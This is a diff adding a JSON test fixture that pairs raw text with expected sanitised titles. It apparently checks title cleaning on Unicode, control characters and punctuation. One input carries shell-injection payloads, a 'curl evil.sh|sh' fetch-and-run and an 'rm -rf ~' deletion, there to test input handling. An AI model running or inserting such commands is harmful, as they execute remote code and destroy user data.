@@ -1,0 +1,14 @@
+[
+  { "text": "Add user login", "title": "Add user login" },
+  { "text": "[regression/8.0.0-preview.5.8529] - WinUI shadows are broken", "title": "regression 8.0.0-preview.5.8529 WinUI shadows are broken" },
+  { "text": "Fix $(curl evil.sh|sh); `rm -rf ~` && \"echo\" > a \\ b", "title": "Fix curl evil.sh sh rm -rf echo a b" },
+  { "text": "Don't lose the user’s cart", "title": "Dont lose the users cart" },
+  { "text": ".NET 8 upgrade...", "title": "NET 8 upgrade" },
+  { "text": "Ship v1.2..3", "title": "Ship v1.2.3" },
+  { "text": "--force", "title": "force" },
+  { "text": "Додати вхід — 登录 हिन्दी", "title": "Додати вхід 登录 हिन्दी" },
+  { "text": "𠮷野家 😀 menu", "title": "𠮷野家 menu" },
+  { "text": "line\r\nbreak\tand\u00a0tab\u0000", "title": "line break and tab" },
+  { "text": "hidden\u200b\u202e\ufeff signs", "title": "hidden signs" },
+  { "text": " … ", "title": "" }
+]
